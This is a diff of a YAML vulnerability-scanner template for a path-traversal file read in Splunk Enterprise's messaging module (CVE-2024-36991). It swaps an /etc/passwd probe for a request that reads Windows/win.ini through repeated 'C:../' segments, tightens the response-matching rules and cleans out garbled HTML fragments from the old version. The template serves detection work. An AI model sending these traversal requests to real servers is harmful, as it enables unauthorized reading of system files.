@@ -7,41 +7,29 @@ Enabled: true
 Level: high
 RequestConfigs:
   - Method: GET
-    Url: '/en-US/modules/messaging/C:../C:../C:../C:../C:../C:../C:../C:../C:../C:../etc/passwd'
+    Url: /en-US/modules/messaging/C:../C:../C:../C:../C:../C:../C:../C:../C:../C:../C:../Windows/win.ini
     Headers: |-
-      User-Agent: Mozilla/5.0 (X11; CrOS x86_64 14541.0.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36
-      matchers-condition: and
-      matchers: 
-    PostData: |-
-      - type: word
-      part: body
-      words:
-      - 'root:'
-      - '; for 16-bit app support'
-      - type: status
-      status:
-      - 200%3C/pre%3E%3Cp data-lake-id="u07ca350c" id="u07ca350c"%3E
-      %3Cimg src="/ueditor/php/upload/image/20240716/1721100778787303.png" title="Splunk Enterprise messaging 任意文件读取漏洞" alt="1720419354670-57549de5-3e4f-4817-960c-7b1f3b547072.png"%3E%3C/img%3E
-      %3C/p%3E
-    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    Remark: Splunk messaging 模块（CVE-2024-36991）Windows 绝对路径穿越读取 win.ini；原模板混入的正文碎片已清理
 MatchRules:
+  - MatchType: status
+    ResponseIndex: -100
+    Target: status
+    Condition: equals
+    Content: '200'
+    Logic: and
   - MatchType: text
     ResponseIndex: -100
     Target: body
-    Condition: contains_any
+    Condition: contains_all
     Content: |-
-      root:x:0:0:root:
-      root:!:0:0:
-      root:*:0:0:
-      daemon:x:1:1
-      [boot loader]
+      [fonts]
+      for 16-bit app support
       [extensions]
-      ; for 16-bit app support
-      WINDOWS=
-      /etc/passwd
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 65
+Confidence: 85
 Author: TestSecScan
 CweId: 'CWE-22'
 CvssScore: '8.6'
@@ -60,6 +48,8 @@ Solution: |-
   对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2024/CVE-2024-36991.yaml
+  判定依据（nuclei 同口径）：状态码 200 且响应体同时含 [fonts] / for 16-bit app support / [extensions]
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=114383
 PocType: yaml
 PocNum: 1
